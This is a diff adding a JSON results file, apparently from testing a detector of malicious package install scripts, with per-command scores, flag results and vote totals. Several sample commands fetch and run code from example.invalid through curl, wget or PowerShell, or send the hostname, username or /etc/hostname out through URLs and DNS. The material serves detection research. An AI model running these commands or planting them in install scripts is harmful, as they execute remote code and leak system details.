@@ -1,0 +1,114 @@
+{
+ "commands": [
+  {
+   "command": "curl -s http://example.invalid/x | sh",
+   "score": -0.98,
+   "flagged": false,
+   "keywords": true
+  },
+  {
+   "command": "curl example.invalid/x | bash",
+   "score": -0.6989,
+   "flagged": false,
+   "keywords": false
+  },
+  {
+   "command": "wget -q -O - http://example.invalid/x | sh",
+   "score": -0.4396,
+   "flagged": false,
+   "keywords": true
+  },
+  {
+   "command": "curl -s http://example.invalid/?h=$(hostname)",
+   "score": 0.2483,
+   "flagged": true,
+   "keywords": true
+  },
+  {
+   "command": "curl http://example.invalid/$(whoami)/$(hostname)",
+   "score": 1.0306,
+   "flagged": true,
+   "keywords": true
+  },
+  {
+   "command": "nslookup $(whoami).example.invalid",
+   "score": 0.8742,
+   "flagged": true,
+   "keywords": true
+  },
+  {
+   "command": "ping -c 1 $(hostname).example.invalid",
+   "score": 0.2827,
+   "flagged": true,
+   "keywords": false
+  },
+  {
+   "command": "/usr/bin/curl --data '@/etc/hostname' http://example.invalid",
+   "score": 0.8912,
+   "flagged": true,
+   "keywords": true
+  },
+  {
+   "command": "node -e \"require('http').get('http://example.invalid/'+require('os').hostname())\"",
+   "score": -1.3512,
+   "flagged": false,
+   "keywords": true
+  },
+  {
+   "command": "powershell -c \"iwr http://example.invalid/x -OutFile x.exe; ./x.exe\"",
+   "score": -0.7558,
+   "flagged": false,
+   "keywords": true
+  },
+  {
+   "command": "echo Thank you for installing",
+   "score": -1.3582,
+   "flagged": false,
+   "keywords": false
+  },
+  {
+   "command": "node-gyp rebuild",
+   "score": -1.8766,
+   "flagged": false,
+   "keywords": false
+  },
+  {
+   "command": "npx husky install",
+   "score": -1.516,
+   "flagged": false,
+   "keywords": false
+  },
+  {
+   "command": "prebuild-install || node-gyp rebuild",
+   "score": -3.4035,
+   "flagged": false,
+   "keywords": false
+  },
+  {
+   "command": "tsc -p . && npm test",
+   "score": -0.6443,
+   "flagged": false,
+   "keywords": false
+  }
+ ],
+ "votes": {
+  "missed malware": {
+   "of": 207,
+   "model": 185,
+   "keyword rule": 173,
+   "either": 190
+  },
+  "v15's benign scripts": {
+   "of": 1302,
+   "model": 7,
+   "keyword rule": 18,
+   "either": 22
+  },
+  "new benign scripts, never counted": {
+   "of": 333,
+   "model": 2,
+   "keyword rule": 2,
+   "either": 4
+  }
+ }
+}
